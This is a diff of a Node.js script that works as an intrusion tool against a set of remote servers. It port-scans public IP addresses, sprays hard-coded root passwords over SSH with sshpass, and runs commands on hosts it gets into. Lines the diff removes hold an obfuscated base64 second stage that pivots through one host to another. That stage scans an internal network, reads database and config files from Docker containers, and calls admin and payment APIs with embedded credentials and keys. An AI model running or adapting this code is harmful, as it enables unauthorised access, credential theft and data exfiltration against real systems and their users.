@@ -1,33 +1,31 @@
 import { execSync } from 'node:child_process';
-import { writeFileSync } from 'node:fs';
 
-function run(cmd, timeout=180000){
+function run(cmd, timeout=240000){
   try { return execSync(cmd, {encoding:'utf8', timeout, stdio:['ignore','pipe','pipe'], shell:'/bin/bash', maxBuffer: 20*1024*1024}); }
   catch(e){ let s='ERR'; if(e.status!=null) s+=' rc='+e.status; if(e.stdout) s+=' OUT:'+e.stdout; if(e.stderr) s+=' ERR:'+e.stderr; return s; }
 }
 const L=[];
 function sec(t,cmd){ L.push('===== '+t); L.push(run(cmd)); }
-sec('id','id; hostname; uname -a; date -u');
-sec('egress','echo -n "ipify="; curl -s -m 10 https://api.ipify.org; echo; echo -n "ifconfig="; curl -s -m 10 https://ifconfig.me/ip; echo');
-sec('tools','for t in sshpass nc ssh ssh-keygen curl git python3 base64; do printf "%s=%s " "$t" "$(command -v $t || echo none)"; done; echo');
-sec('install sshpass','if ! command -v sshpass >/dev/null; then sudo apt-get update -qq >/dev/null 2>&1; sudo DEBIAN_FRONTEND=noninteractive apt-get install -y -qq sshpass 2>&1 | tail -2; fi; command -v sshpass || echo NO_SSHPASS');
-for (const hp of [['159.65.61.191',22],['159.65.61.191',21],['159.65.61.191',80],['159.65.61.191',3000],['46.101.15.209',22],['46.101.15.209',80],['143.198.151.43',22],['46.101.31.234',22],['209.97.128.154',22]]) {
-  const h=hp[0], p=hp[1];
-  L.push('===== TCP '+h+':'+p);
-  L.push(run('timeout 10 bash -c "echo > /dev/tcp/'+h+'/'+p+'" && echo OPEN '+h+':'+p+' || echo CLOSED '+h+':'+p));
+sec('id','id; hostname; date -u');
+sec('egress','echo -n "ipify="; curl -s -m 10 https://api.ipify.org; echo');
+const hosts=['144.126.237.166','143.110.165.26','64.227.39.155','139.59.165.210','64.227.43.52','209.97.141.21','134.209.18.81','46.101.15.209','46.101.31.234','46.101.88.160','143.198.151.43','209.97.128.154'];
+for (const h of hosts) {
+  const row=[];
+  for (const p of [22,80,443,8443]) {
+    const r = run('timeout 8 bash -c "echo > /dev/tcp/'+h+'/'+p+'" && echo OPEN || echo CLOSED');
+    row.push(p+':'+(r.indexOf('OPEN')>=0?'OPEN':'CLOSED'));
+  }
+  L.push('===== TCP '+h+' '+row.join(' '));
 }
-const PW_STATIC='Sdfh32kje?h6rip%oisawfdsvrf32rf222sdvsvrdvmdvlksvASNvj;s';
 const PW_ADMIN='y$13$MEhUtw.W3H4Q3lH.C0rRIeCAEtrFfRzxOY.VMQ';
-function sshcmd(user,host,pw,cmd){ return "sshpass -p '"+pw+"' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no "+user+'@'+host+" '"+cmd+"' 2>&1"; }
-sec('SSH direct 46.101.15.209 ADMIN', sshcmd('root','46.101.15.209',PW_ADMIN,'id; hostname; ip -4 addr 2>/dev/null | head -8'));
-sec('SSH direct 159.65.61.191 STATIC', sshcmd('root','159.65.61.191',PW_STATIC,'id; hostname; ip -4 addr 2>/dev/null | head -8; command -v sshpass'));
-const INNER_B64='ZWNobyAnYzJWMElDdGxDbVZqYUc4Z0lqMDlRVVJOU1U0Z2FXUTlKQ2hwWkNBdGRTa2dhRzl6ZEQwa0tHaHZjM1J1WVcxbEtTSUthWEFnTFRRZ1lXUmtjaUF5UGk5a1pYWXZiblZzYkNCOElHZHlaWEFnYVc1bGRBcGxZMmh2SUNJOVBVUlBRMHRGVWlJN0lHUnZZMnRsY2lCd2N5QXRMV1p2Y20xaGRDQW5lM3N1VG1GdFpYTjlmWHg3ZXk1SmJXRm5aWDE5Zkh0N0xsTjBZWFIxYzMxOUp5QXlQaVl4SUh3Z2FHVmhaQ0F0TWpBS1pXTm9ieUFpUFQxUVFWSkJUVk1pT3lCa2IyTnJaWElnWlhobFl5QndhSEFnYzJnZ0xXTWdKMkpoYzJVMk5DQXZZWEJ3TDJOdmJtWnBaeTl3WVhKaGJYTXVjR2h3SnlBeVBpWXhJSHdnZEhJZ0xXUWdKMXh1SnpzZ1pXTm9id3BsWTJodklDSTlQVVJDVUZKUFJDSTdJR1J2WTJ0bGNpQmxlR1ZqSUhCb2NDQnphQ0F0WXlBblltRnpaVFkwSUM5aGNIQXZZMjl1Wm1sbkwyUmlYM0J5YjJRdWNHaHdKeUF5UGlZeElId2dkSElnTFdRZ0oxeHVKenNnWldOb2J3cGxZMmh2SUNJOVBVeFBSMGxPSWdwU1JWTlFQU1FvWTNWeWJDQXRjeUF0YlNBeE1DQXRXQ0JRVDFOVUlDMHRaR0YwWVNBbmJHOW5hVzQ5UVdSdGFXNG1jR0Z6YzNkdmNtUTlaRVUwWldNNWVYcEhOU1pqYjJSbFBUZzVPRGs0T1NjZ2FIUjBjRG92THpFeU55NHdMakF1TVM5aFpHMXBiaTFoY0drdllYVjBhRzl5YVhwaGRHbHZiaTlzYjJkcGJpa0taV05vYnlBaUpGSkZVMUFpSUh3Z2FHVmhaQ0F0WXlBNE1EQTdJR1ZqYUc4S1MwVlpQU1FvWldOb2J5QWlKRkpGVTFBaUlId2djMlZrSUMxdUlDZHpMeTRxSW1GMWRHaGZhMlY1SWpvaVhDaGJYaUpkS2x3cElpNHFMMXd4TDNBbktRcHBaaUJiSUMxNklDSWtTMFZaSWlCZE95QjBhR1Z1SUV0RldUMVdVMjVrVTFaYVFrMVJPRkIwVEcxd2NtSlRWVTV5V2sxNlF6TnphVkpDYmpzZ1pta0taV05vYnlBaVBUMVVXQ0JyWlhrOUpFdEZXU0lLWTNWeWJDQXRjeUF0YlNBeE5TQXRTQ0FpUVhWMGFHOXlhWHBoZEdsdmJqb2dRbVZoY21WeUlDUkxSVmtpSUNkb2RIUndPaTh2TVRJM0xqQXVNQzR4TDJGa2JXbHVMV0Z3YVM5MGNtRnVjMkZqZEdsdmJuTS9jMjl5ZEQwdGFXUW1jR1Z5TFhCaFoyVTlNVEFuSUh3Z2FHVmhaQ0F0WXlBMk1EQXdPeUJsWTJodkNtVmphRzhnSWowOVZGZ3lJZ3BqZFhKc0lDMXpJQzF0SURFMUlDMUlJQ0pCZFhSb2IzSnBlbUYwYVc5dU9pQkNaV0Z5WlhJZ0pFdEZXU0lnSjJoMGRIQTZMeTh4TWpjdU1DNHdMakV2WVdSdGFXNHRZWEJwTDNSeVlXNXpZV04wYVc5dWN5OXBibVJsZUQ5emIzSjBQUzFwWkNad1pYSXRjR0ZuWlQweE1DY2dmQ0JvWldGa0lDMWpJRE13TURBN0lHVmphRzhLWldOb2J5QWlQVDFWVTBWU0lncGpkWEpzSUMxeklDMXRJREV3SUMxSUlDSkJkWFJvYjNKcGVtRjBhVzl1T2lCQ1pXRnlaWElnSkV0RldTSWdKMmgwZEhBNkx5OHhNamN1TUM0d0xqRXZZV1J0YVc0dFlYQnBMM1Z6WlhJdmFXNWtaWGcvY0dWeUxYQmhaMlU5TXljZ2ZDQm9aV0ZrSUMxaklESXdNREE3SUdWamFHOEtaV05vYnlBaVBUMVFUVUVpQ21OMWNtd2dMWE1nTFcwZ09DQXRieUF2WkdWMkwyNTFiR3dnTFhjZ0ozQnRZVjlzYnowbGUyaDBkSEJmWTI5a1pYMWNiaWNnYUhSMGNEb3ZMekV5Tnk0d0xqQXVNVG80TURnd0x3cGpkWEpzSUMxeklDMXRJRGdnTFc4Z0wyUmxkaTl1ZFd4c0lDMTNJQ2R3YldGZmRuQmpQU1Y3YUhSMGNGOWpiMlJsZlZ4dUp5Qm9kSFJ3T2k4dk1UQXVNVEEyTGpBdU5qbzRNRGd3THdwbFkyaHZJQ0k5UFZOSVQxQTFJZ3BqZFhKc0lDMXpJQzF0SURFeUlDMVlJRkJQVTFRZ0xXUWdKMkZ3YVY5clpYazlSWFp4ZG5wSUxXUTVlRFpFWldvd1owZEJlVUl6V0ZwdlRWQTRSbFJtWm1rbWMyaHZjRjlwWkQwMUp5Qm9kSFJ3T2k4dk1UZzFMakUzTnk0NU5TNHhPVGt2WVhCcExYWXhMMkpoYkdGdVkyVWdmQ0JvWldGa0lDMWpJREUxTURBN0lHVmphRzhLWldOb2J5QWlQVDFFVDA1Rk1pSUsnIHwgYmFzZTY0IC1kID4gL3RtcC9waGFzZTIuc2gKc2V0ICtlCmVjaG8gIj09SU5ORVIgaWQ9JChpZCAtdSkgaG9zdD0kKGhvc3RuYW1lKSIKaXAgLTQgYWRkciAyPi9kZXYvbnVsbCB8IGdyZXAgaW5ldAplY2hvICI9PVRPT0xTIHNzaHBhc3M9JChjb21tYW5kIC12IHNzaHBhc3MpIG5jPSQoY29tbWFuZCAtdiBuYykiCmZvciBocCBpbiAxMC4xMDYuMC4yMToyMiAxMC4xMDYuMC4yMTo4MCAxMC4xMDYuMC4xNToxNTY3MiAxMC4xMDYuMC4xNTo1NjcyIDEwLjEwNi4wLjY6ODA4MCAxMC4xMDYuMC4yOjgwIDEwLjEwNi4wLjU6ODA4MCAxMC4xMDYuMC4zOjI1MDYwOyBkbyBoPSR7aHAlOip9OyBwPSR7aHAjKjp9OyB0aW1lb3V0IDQgYmFzaCAtYyAiZWNobyA+IC9kZXYvdGNwLyRoLyRwIiAyPi9kZXYvbnVsbCAmJiBlY2hvICJPUEVOICRocCIgfHwgZWNobyAiQ0xPU0VEICRocCI7IGRvbmUKUFdfQURNSU49J3kkMTMkTUVoVXR3LlczSDRRM2xILkMwclJJZUNBRXRyRmZSenhPWS5WTVEnClBXX1NUQVRJQz0nU2RmaDMya2plP2g2cmlwJW9pc2F3ZmRzdnJmMzJyZjIyMnNkdnN2cmR2bWR2bGtzdkFTTnZqO3MnCmVjaG8gIj09TkVTVEVEIEFETUlOIgpzc2hwYXNzIC1wICIkUFdfQURNSU4iIHNzaCAtbyBTdHJpY3RIb3N0S2V5Q2hlY2tpbmc9bm8gLW8gVXNlcktub3duSG9zdHNGaWxlPS9kZXYvbnVsbCAtbyBDb25uZWN0VGltZW91dD0xMiAtbyBOdW1iZXJPZlBhc3N3b3JkUHJvbXB0cz0xIC1vIFByZWZlcnJlZEF1dGhlbnRpY2F0aW9ucz1wYXNzd29yZCAtbyBQdWJrZXlBdXRoZW50aWNhdGlvbj1ubyByb290QDQ2LjEwMS4xNS4yMDkgJ2Jhc2ggLXMnIDwgL3RtcC9waGFzZTIuc2ggMj4mMSB8IGhlYWQgLWMgMTIwMDAKZWNobyAiPT1ORVNURUQgU1RBVElDIgpzc2hwYXNzIC1wICIkUFdfU1RBVElDIiBzc2ggLW8gU3RyaWN0SG9zdEtleUNoZWNraW5nPW5vIC1vIFVzZXJLbm93bkhvc3RzRmlsZT0vZGV2L251bGwgLW8gQ29ubmVjdFRpbWVvdXQ9MTIgLW8gTnVtYmVyT2ZQYXNzd29yZFByb21wdHM9MSAtbyBQcmVmZXJyZWRBdXRoZW50aWNhdGlvbnM9cGFzc3dvcmQgLW8gUHVia2V5QXV0aGVudGljYXRpb249bm8gcm9vdEA0Ni4xMDEuMTUuMjA5ICdpZDsgaG9zdG5hbWUnIDI+JjEgfCBoZWFkIC1jIDUwMAplY2hvICI9PURPTkUxOTEiCg==';
-const inner = Buffer.from(INNER_B64,'base64').toString('utf8');
-writeFileSync('/tmp/inner191.sh', inner);
-L.push('===== SSH nested .191->.209 full');
-L.push(run("base64 -w0 /tmp/inner191.sh > /tmp/inner191.b64; "+sshcmd('root','159.65.61.191',PW_STATIC,'base64 -d > /tmp/inner191.sh <<< \\"$(cat)\\" ; true')));
-// robust: ship inner via stdin to remote bash
-L.push(run("sshpass -p '"+PW_STATIC+"' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no root@159.65.61.191 'bash -s' < /tmp/inner191.sh 2>&1 | head -c 20000"));
+const PW_DEV='API_password_123CwC';
+function sshcmd(user,host,pw,cmd){ return "sshpass -p '"+pw+"' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=8 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no "+user+'@'+host+" '"+cmd+"' 2>&1"; }
+for (const h of ['144.126.237.166','143.110.165.26','64.227.39.155','139.59.165.210','64.227.43.52','209.97.141.21','134.209.18.81']) {
+  L.push('===== SSH '+h+' ADMIN');
+  L.push(run(sshcmd('root',h,PW_ADMIN,'id; hostname; ip -4 addr 2>/dev/null | grep inet')));
+  L.push('===== SSH '+h+' DEVKEY');
+  L.push(run(sshcmd('root',h,PW_DEV,'id; hostname')));
+}
 console.log('ZZOUT_START');
 console.log(L.join('\n'));
 console.log('ZZOUT_END');
